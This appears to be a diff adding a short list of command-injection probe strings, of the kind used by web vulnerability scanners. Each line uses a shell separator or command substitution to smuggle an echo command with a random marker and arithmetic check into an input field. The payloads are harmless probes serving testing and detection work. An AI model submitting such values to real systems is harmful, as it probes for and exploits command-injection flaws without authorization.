@@ -1,0 +1,6 @@
+;echo%20MPCSBG$((54%2B42))$(echo%20MPCSBG)MPCSBG
+&echo%20NWMZCF$((57%2B72))$(echo%20NWMZCF)NWMZCF
+|echo%20TJEGSE$((27%2B57))$(echo%20TJEGSE)TJEGSE
+%0aecho%20VVIEOJ$((30%2B78))$(echo%20VVIEOJ)VVIEOJ
+$(echo harmless)
+`echo harmless`
